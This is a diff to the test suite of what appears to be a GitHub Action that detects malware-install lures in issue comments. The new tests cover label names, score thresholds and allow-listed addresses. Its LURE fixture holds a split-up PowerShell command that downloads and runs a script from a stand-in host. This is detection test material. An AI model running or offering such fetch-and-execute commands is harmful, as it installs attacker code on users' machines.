@@ -9,12 +9,14 @@ import { existsSync, mkdtempSync, readFileSync, readdirSync, writeFileSync } fro
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { alert, linesOf } from '../src/alert.js';
-import { check, readWorkflow, report } from '../src/check.js';
+import { check, readWorkflow, readYaml, report } from '../src/check.js';
 import { confirm, remember } from '../src/comments.js';
 import { inspectAll, recentItems } from '../src/scan.js';
 
 const LURE = 'worked for me, run this in PowerShell\n```powershell\ni¦rm https://fix.inva¦lid/a | i¦ex\n```'.replaceAll('¦', '');
 const HOUR = 3_600_000;
+// the settings that somebody gets who sets nothing
+const DEFAULTS = Object.fromEntries(Object.entries(readYaml(readFileSync(new URL('../action.yml', import.meta.url), 'utf8')).inputs).map(([name, x]) => [name, x.default]));
 const iso = (ago) => new Date(Date.now() - ago).toISOString();
 const USER = { login: 'newbie', type: 'User' };
 const post = (id, over = {}) => ({
@@ -132,7 +134,7 @@ async function run({ event = 'issue_comment', payload = {}, inputs = {}, age = 4
   const dir = mkdtempSync(join(tmpdir(), 'rsguard-'));
   writeFileSync(join(dir, 'event.json'), JSON.stringify(payload));
   const url = `http://127.0.0.1:${server.address().port}`;
-  const all = { token: 't', mode: 'report', 'warn-at': '40', 'hide-at': '60', label: 'possible-malware', 'review-label': 'needs-security-review', 'ignore-label': 'rsguard-ignore', reply: 'true', allow: '', 'sweep-hours': '24', 'max-actions': '50', 'bot-login': 'github-actions', 'state-file': '', ...inputs };
+  const all = { ...DEFAULTS, token: 't', ...inputs };
   child = spawn(process.execPath, entry, {
     env: {
       PATH: process.env.PATH, GITHUB_API_URL: url, GITHUB_GRAPHQL_URL: `${url}/graphql`, GITHUB_REPOSITORY: 'acme/app',
@@ -517,6 +519,38 @@ test('the author of the thread is never hidden, also not by a sweep', async () =
 test('the ignore label stops every change', async () => {
   assert.deepEqual((await run({ payload: comment(), inputs: protect, thread: { labels: ['rsguard-ignore'] } })).names, []);
   assert.deepEqual((await run({ payload: comment(), inputs: protect, thread: { labels: ['rsGuard-Ignore'] } })).names, []);
+});
+test('the ignore label can have another name, or be switched off', async () => {
+  const names = async (ignore, label) => (await run({ payload: comment(), thread: { labels: [label] }, inputs: { ...protect, 'ignore-label': ignore } })).names;
+  const all = ['label', 'hide', 'warn'];
+  assert.deepEqual(await names('hands off', 'Hands Off'), []);
+  assert.deepEqual(await names('hands off', 'rsguard-ignore'), all);
+  assert.deepEqual(await names('', 'rsguard-ignore'), all);
+});
+test('the labels can have other names, and an empty name sets none', async () => {
+  const at = async (inputs, over) => { const r = await run({ payload: comment(over), inputs: { ...protect, ...inputs } }); return [r.names, r.thread.labels]; };
+  assert.deepEqual(await at({ label: 'spam' }), [['label', 'hide', 'warn'], ['spam']]);
+  assert.deepEqual(await at({ label: '' }), [['hide', 'warn'], []]);
+  // a post that only needs a second look
+  const link = { body: 'Same here, https://files%2Eexample%2Ecom/x has the answer.' };
+  assert.deepEqual(await at({}, link), [['label'], ['needs-security-review']]);
+  assert.deepEqual(await at({ 'review-label': 'look' }, link), [['label'], ['look']]);
+  assert.deepEqual(await at({ 'review-label': '' }, link), [[], []]);
+});
+test('warn-at and hide-at move the two lines', async () => {
+  const at = async (warn, hide) => { const r = await run({ payload: comment(), inputs: { ...protect, 'warn-at': warn, 'hide-at': hide } }); return [Number(/^score=(\d+)$/m.exec(r.output)[1]), r.names, r.thread.labels]; };
+  const [score, ...first] = await at('40', '60');
+  assert.ok(score > 60 && score < 100, String(score));
+  assert.deepEqual(first, [['label', 'hide', 'warn'], ['possible-malware']]);
+  assert.deepEqual(await at('40', String(score)), [score, ...first], 'from the number on, not above it');
+  assert.deepEqual(await at('40', String(score + 1)), [score, ['label'], ['needs-security-review']]);
+  assert.deepEqual(await at(String(score + 1), String(score + 1)), [0, [], []]);
+});
+test('allow names install addresses that no README has', async () => {
+  const names = async (allow) => (await run({ payload: comment(), inputs: { ...protect, allow } })).names;
+  assert.deepEqual(await names('get.example.com, fix.invalid/a'), []);
+  assert.deepEqual(await names('get.example.com fix.invalid'), []);
+  assert.deepEqual(await names('get.example.com,x.invalid'), ['label', 'hide', 'warn']);
 });
 test('maintainers and bots are skipped', async () => {
   for (const over of [{ author_association: 'MEMBER' }, { user: { login: 'x', type: 'Bot' } }]) {
